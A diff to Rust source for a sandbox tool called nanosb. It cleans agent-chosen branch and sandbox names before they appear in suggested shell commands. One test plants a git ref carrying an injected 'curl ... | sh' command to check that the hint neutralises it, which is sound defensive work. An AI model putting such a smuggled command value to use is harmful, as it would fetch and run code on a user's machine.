@@ -1,5 +1,6 @@
 //! FFI-free deploy helpers shared by the CLI and host-side consumers.
 
+use nanosb_platform::shell;
 use std::path::{Path, PathBuf};
 use std::time::Duration;
 
@@ -869,7 +870,9 @@ pub fn saved_at_stop(sandbox_dir: &Path) -> Option<String> {
 fn saved_at_stop_on(sandbox_dir: &Path, windows: bool) -> Option<String> {
     let at = saved_work_on(sandbox_dir, windows)?;
     let merge = match at.split_once(" (commit ") {
-        Some((to, _)) if to.starts_with("refs/nanosb") => format!(" (`git merge {to}`)"),
+        Some((to, _)) if to.starts_with("refs/nanosb") && shell::is_plain(to) => {
+            format!(" (`git merge {to}`)")
+        }
         _ => String::new(),
     };
     Some(format!("Its work was saved to the project as {at}{merge}."))
@@ -892,7 +895,8 @@ pub(crate) fn saved_work_on(sandbox_dir: &Path, windows: bool) -> Option<String>
         now.unwrap_or(to)
     });
     Some(match at {
-        Some(to) => format!("{to} (commit {head})"),
+        // (The user may copy it: an agent can choose the name of a branch.)
+        Some(to) => format!("{} (commit {head})", shell::cleaned(&to)),
         // Saved by an earlier version, which did not say where.
         None => format!("commit {head} (`git for-each-ref refs/nanosb` lists where)"),
     })
@@ -1297,7 +1301,8 @@ pub(crate) fn refuse_removal_on(sandbox_dir: &Path, windows: bool) -> Result<(),
     let name = sandbox_dir.file_name().unwrap_or_default();
     let name = name.to_string_lossy();
     Err(format!(
-        "sandbox '{name}' was kept: {why} (`nanosb rm --discard-unsaved {name}`)"
+        "sandbox '{name}' was kept: {why} (`nanosb rm --discard-unsaved {}`)",
+        shell::word_or(&name, "name")
     ))
 }
 
@@ -1385,8 +1390,9 @@ fn own_disk_notice(
     let name = sandbox_dir.file_name().unwrap_or_default();
     let name = name.to_string_lossy();
     format!(
-        "this sandbox was made with a clone of {} on its own disk and keeps it; {saved}. A new one works in the folder itself, as on macOS and Linux. To change over: stop it, copy out what git ignores, `nanosb rm --discard-unsaved {name}`, and apply again. To keep it this way, write `mode: isolated` under `workspace:`.",
-        project.path.display()
+        "this sandbox was made with a clone of {} on its own disk and keeps it; {saved}. A new one works in the folder itself, as on macOS and Linux. To change over: stop it, copy out what git ignores, `nanosb rm --discard-unsaved {}`, and apply again. To keep it this way, write `mode: isolated` under `workspace:`.",
+        project.path.display(),
+        shell::word_or(&name, "name")
     )
 }
 
@@ -1438,6 +1444,7 @@ pub(crate) fn save_by_cli_on(sandbox_dir: &Path, name: &str, windows: bool) -> S
     if no_save_reaches_on(sandbox_dir, windows) {
         return String::new();
     }
+    let name = shell::word_or(name, "name");
     if work_now_on(sandbox_dir, windows).is_none() {
         return format!(" (`nanosb rm --discard-unsaved {name}`)");
     }
@@ -1465,8 +1472,8 @@ pub fn own_clone_files(sandbox_dir: &Path, done: &dyn Fn(usize)) -> Result<usize
             // work can be saved.
             match sandbox::clone_worker::met_a_limit() {
                 true => format!(
-                    "{why}. `nanosb cleanup --no-limits --clone {}`, run in the project folder, saves its work to the project; then remove this sandbox and create it again",
-                    clone.display()
+                    "{why}. `{} --no-limits`, run in the project folder, saves its work to the project; then remove this sandbox and create it again",
+                    sandbox::project::cleanup_command(&clone.to_string_lossy())
                 ),
                 false => why,
             }
@@ -2248,6 +2255,21 @@ pub(crate) mod tests {
             stop.contains("`git merge refs/nanosb/a1-moved-1`"),
             "{stop}"
         );
+        // A ref in a command is always a plain name. (Recorded by an earlier version.)
+        let odd = "refs/nanosb/x;curl${IFS}y|sh";
+        super::record_saved(dir, "t1", &head, odd, "", &[]).unwrap();
+        git(&["update-ref", "-d", "refs/nanosb/a1-moved-1"]);
+        let packed = std::fs::read_to_string(dir.join(".git/packed-refs")).unwrap_or_default();
+        std::fs::write(
+            dir.join(".git/packed-refs"),
+            format!("{packed}{head} {odd}\n"),
+        )
+        .unwrap();
+        let stop = super::saved_at_stop_on(dir, true).unwrap();
+        assert!(!stop.contains("git merge"), "{stop}");
+        assert!(stop.contains("refs/nanosb/x?curl??IFS?y?sh"), "{stop}");
+        std::fs::write(dir.join(".git/packed-refs"), packed).unwrap();
+        super::record_saved(dir, "t1", &head, to, "", &[]).unwrap();
         // One that went on from it has it.
         let on = git(&["commit-tree", "-m", "on", "-p", &head, &tree]);
         git(&["update-ref", to, &on]);
